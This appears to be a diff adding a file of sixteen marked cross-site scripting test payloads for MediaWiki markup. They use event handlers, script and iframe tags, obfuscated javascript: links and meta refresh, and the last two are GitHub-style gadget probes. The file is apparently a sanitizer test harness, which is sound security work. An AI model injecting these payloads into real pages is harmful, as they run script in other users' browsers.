@@ -1,0 +1,50 @@
+MARK-mediawiki-1
+<img src=x onerror=window.__xss=(window.__xss||[]).concat('mediawiki-1')>
+
+MARK-mediawiki-2
+<svg onload=window.__xss=(window.__xss||[]).concat('mediawiki-2')></svg>
+
+MARK-mediawiki-3
+<script>window.__xss=(window.__xss||[]).concat('mediawiki-3')</script>
+
+MARK-mediawiki-4
+[javascript:window.__xss=(window.__xss||[]).concat('mediawiki-4') clickme]
+
+MARK-mediawiki-5
+<html><img src=x onerror=window.__xss=(window.__xss||[]).concat('mediawiki-5')></html>
+
+MARK-mediawiki-6
+<iframe srcdoc="<script>window.__xss=(window.__xss||[]).concat('mediawiki-6')</script>"></iframe>
+
+MARK-mediawiki-7
+{| class="wikitable"
+|-
+| onmouseover="window.__xss=(window.__xss||[]).concat('mediawiki-7')" | hover me
+|}
+
+MARK-mediawiki-8
+[[File:Example.png|link=javascript:window.__xss=(window.__xss||[]).concat('mediawiki-8')]]
+
+MARK-mediawiki-9
+<meta http-equiv="refresh" content="0;url=javascript:window.__xss=(window.__xss||[]).concat('mediawiki-9')">
+
+MARK-mediawiki-10
+<details open ontoggle=window.__xss=(window.__xss||[]).concat('mediawiki-10')>x</details>
+
+MARK-mediawiki-11
+[jAvAsCrIpT:window.__xss=(window.__xss||[]).concat('mediawiki-11') x]
+
+MARK-mediawiki-12
+<a href="javascript&#58;window.__xss=(window.__xss||[]).concat('mediawiki-12')">x</a>
+
+MARK-mediawiki-13
+<img src="x" alt="<!--" onerror=window.__xss=(window.__xss||[]).concat('mediawiki-13') data-x="-->">
+
+MARK-mediawiki-14
+<svg><animate onbegin=window.__xss=(window.__xss||[]).concat('mediawiki-14') attributeName=x dur=1s></animate></svg>
+
+MARK-mediawiki-15
+<include-fragment src="/gh2-hack/finfeed-store/raw/main/marker"></include-fragment>
+
+MARK-mediawiki-16
+<a href="#" data-hydro-click="{}" data-turbo-frame="x" class="js-x">gadget</a>
